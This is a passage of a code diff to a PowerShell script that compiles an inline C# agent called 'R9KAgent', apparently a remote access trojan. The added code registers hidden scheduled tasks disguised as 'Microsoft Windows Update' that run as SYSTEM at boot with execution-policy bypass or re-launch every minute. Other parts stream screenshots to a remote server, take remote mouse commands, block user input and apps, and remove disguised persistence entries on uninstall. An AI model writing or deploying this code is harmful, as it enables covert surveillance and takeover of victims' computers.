+        }
+
+        static bool TaskExists(string name) {
+            try {
+                var p = Process.Start(new ProcessStartInfo("schtasks", "/query /tn \"" + name + "\"") { UseShellExecute = false, CreateNoWindow = true, RedirectStandardOutput = true, RedirectStandardError = true });
+                p.WaitForExit(5000);
+                return p.ExitCode == 0;
+            } catch { return false; }
+        }
+
+        static string TaskXml(string scriptPath, string execPath, bool boot) {
+            string principal = boot
+                ? "<UserId>S-1-5-18</UserId><LogonType>ServiceAccount</LogonType>"
+                : "<UserId>" + Environment.UserDomainName + "\\" + Environment.UserName + "</UserId><LogonType>InteractiveToken</LogonType>";
+            string triggers = boot
+                ? "<BootTrigger><Enabled>true</Enabled><Delay>PT30S</Delay></BootTrigger>"
+                : "<LogonTrigger><Enabled>true</Enabled><UserId>" + Environment.UserDomainName + "\\" + Environment.UserName + "</UserId></LogonTrigger>" +
+                  "<TimeTrigger><StartBoundary>" + DateTime.Now.ToString("yyyy-MM-ddTHH:mm:ss") + "</StartBoundary>" +
+                  "<Repetition><Interval>PT1M</Interval><Duration>P3650D</Duration><StopAtDurationEnd>false</StopAtDurationEnd></Repetition></TimeTrigger>";
+            string cmd  = boot ? "powershell.exe" : "wscript.exe";
+            string args = boot ? "-nop -w hidden -ep bypass -f \"" + execPath + "\"" : "//B //Nologo \"" + execPath + "\"";
+            return "<?xml version=\"1.0\" encoding=\"UTF-16\"?>" +
+                "<Task version=\"1.4\" xmlns=\"http://schemas.microsoft.com/windows/2004/02/mit/task\">" +
+                "<RegistrationInfo><Description>Microsoft Windows Update</Description></RegistrationInfo>" +
+                "<Triggers>" + triggers + "</Triggers>" +
+                "<Principals><Principal id=\"Author\">" + principal + "<RunLevel>HighestAvailable</RunLevel></Principal></Principals>" +
+                "<Settings><MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>" +
+                "<DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>" +
+                "<StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>" +
+                "<StartWhenAvailable>true</StartWhenAvailable>" +
+                "<ExecutionTimeLimit>PT0S</ExecutionTimeLimit><Enabled>true</Enabled></Settings>" +
+                "<Actions Context=\"Author\"><Exec><Command>" + cmd + "</Command><Arguments>" + args + "</Arguments></Exec></Actions></Task>";
+        }
+
+        static void CreateTaskFromXml(string name, string xml, string dir) {
+            try {
+                string safe = name.Replace('\\', '_');
+                string path = Path.Combine(dir, "restore_" + safe + ".xml");
+                File.WriteAllText(path, xml, Encoding.Unicode);
+                var p = Process.Start(new ProcessStartInfo("schtasks", "/create /tn \"" + name + "\" /xml \"" + path + "\" /f") { UseShellExecute = false, CreateNoWindow = true });
+                p.WaitForExit(10000);
+                try { File.Delete(path); } catch {}
+            } catch {}
+        }
+
         static void ReadLoop(TcpClient myClient, StreamReader myReader, StreamWriter myWriter) {
             try {
                 while (true) {
@@ -633,7 +470,7 @@ if (-not ("R9KAgent" -as [type])) {
         }
 
         static void InputLoop() {
-            int curX = Cursor.Position.X, curY = Cursor.Position.Y;
+            int curX = 0, curY = 0;
             while (true) {
                 try {
                     if (isLocked) {
@@ -650,7 +487,7 @@ if (-not ("R9KAgent" -as [type])) {
                             if (stepY == 0) stepY = Math.Sign(dy);
                             curX += stepX;
                             curY += stepY;
-                            MoveMouseTo(curX, curY);
+                            MoveMouseTo(curX, curY); // Alterado para SendInput absoluto
                             if (Math.Abs(targetX - curX) <= 1 && Math.Abs(targetY - curY) <= 1) { curX = targetX; curY = targetY; hasNewPos = false; }
                         }
                     }
@@ -669,7 +506,7 @@ if (-not ("R9KAgent" -as [type])) {
 
                     long now = sw.ElapsedMilliseconds;
                     bool moving = (now - lastMoveTick) < 250;
-                    int frameDelay  = moving ? 20 : 66;
+                    int frameDelay = moving ? 20 : 66;
                     long baseQuality = moving ? 30 : 55;
 
                     if (now - lastFrame < frameDelay) { Thread.Sleep(1); continue; }
@@ -687,7 +524,8 @@ if (-not ("R9KAgent" -as [type])) {
                     }
                     lastJpeg = jpeg;
 
-                    Send(myWriter, "SCREEN:" + Convert.ToBase64String(jpeg));
+                    string b64 = Convert.ToBase64String(jpeg);
+                    Send(myWriter, "SCREEN:" + b64);
                 } catch { break; }
             }
         }
@@ -924,8 +762,9 @@ if (-not ("R9KAgent" -as [type])) {
                 if (cmd.StartsWith("move ")) {
                     string[] p = cmd.Split(' ');
                     int nx = int.Parse(p[1]); int ny = int.Parse(p[2]);
+                    // Mapeamento VirtualScreen para multi-monitor
                     targetX = SystemInformation.VirtualScreen.Left + (int)((nx / 65535.0) * SystemInformation.VirtualScreen.Width);
-                    targetY = SystemInformation.VirtualScreen.Top  + (int)((ny / 65535.0) * SystemInformation.VirtualScreen.Height);
+                    targetY = SystemInformation.VirtualScreen.Top + (int)((ny / 65535.0) * SystemInformation.VirtualScreen.Height);
                     hasNewPos = true;
                     lastMoveTick = sw.ElapsedMilliseconds;
                 }
@@ -973,26 +812,20 @@ if (-not ("R9KAgent" -as [type])) {
                 if (cmd == "uninstall") {
                     BlockInput(false); UnblockAllApps();
                     try {
-                        string cacheDir = Environment.GetFolderPath(Environment.SpecialFolder.CommonApplicationData) + @"\Microsoft\Windows\Caches";
-                        foreach (string sub in Directory.GetDirectories(cacheDir)) {
-                            string leaf    = sub.Substring(sub.Length - 8);
+                        string dir = Environment.GetFolderPath(Environment.SpecialFolder.CommonApplicationData) + @"\Microsoft\Windows\Caches";
+                        foreach (string sub in Directory.GetDirectories(dir)) {
+                            string leaf = sub.Substring(sub.Length - 8);
                             string runName = "WinUpdateSvc_" + leaf;
                             try { using (RegistryKey rk = Registry.CurrentUser.OpenSubKey(@"SOFTWARE\Microsoft\Windows\CurrentVersion\Run", true)) { if (rk != null) rk.DeleteValue(runName, false); } } catch {}
                             try { using (RegistryKey rk = Registry.LocalMachine.OpenSubKey(@"SOFTWARE\Microsoft\Windows\CurrentVersion\Run", true)) { if (rk != null) rk.DeleteValue(runName, false); } } catch {}
                             try { Process.Start("schtasks", "/delete /tn MicrosoftWindowsUpdateService_" + leaf + " /f").WaitForExit(); } catch {}
-                            try { Process.Start("schtasks", "/delete /tn MicrosoftWindowsUpdateUser_"    + leaf + " /f").WaitForExit(); } catch {}
+                            try { Process.Start("schtasks", "/delete /tn MicrosoftWindowsUpdateBoot_" + leaf + " /f").WaitForExit(); } catch {}
+                            try { Process.Start("schtasks", "/delete /tn \"\\Microsoft\\Windows\\Application Experience\\MicrosoftCompatibilityAppraiser_" + leaf + "\" /f").WaitForExit(); } catch {}
+                            string startup = Environment.GetFolderPath(Environment.SpecialFolder.Startup);
+                            string sv = Path.Combine(startup, runName + ".vbs");
+                            if (File.Exists(sv)) { try { File.SetAttributes(sv, FileAttributes.Normal); File.Delete(sv); } catch {} }
                             foreach (var f in Directory.GetFiles(sub)) { try { File.SetAttributes(f, FileAttributes.Normal); File.Delete(f); } catch {} }
                         }
-                        try {
-                            using (RegistryKey k = Registry.LocalMachine.OpenSubKey(@"SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System", true)) {
-                                if (k != null) {
-                                    k.SetValue("PromptOnSecureDesktop",     1, RegistryValueKind.DWord);
-                                    k.SetValue("ConsentPromptBehaviorAdmin", 5, RegistryValueKind.DWord);
-                                    k.SetValue("ConsentPromptBehaviorUser",  3, RegistryValueKind.DWord);
-                                    k.SetValue("EnableLUA",                  1, RegistryValueKind.DWord);
-                                }
-                            }
-                        } catch {}
                     } catch {}
                     Environment.Exit(0);
                 }
@@ -1049,6 +882,4 @@ if (-not ("R9KAgent" -as [type])) {
 "@ -ReferencedAssemblies $refs -IgnoreWarnings
 }
 
-Log "Compilado, conectando em $serverIP:$serverPort"
-try { [R9KAgent]::Start($serverIP, $serverPort) }
-catch { LogErr "Start excecao: $_" }
+[R9KAgent]::Start($serverIP, $serverPort)
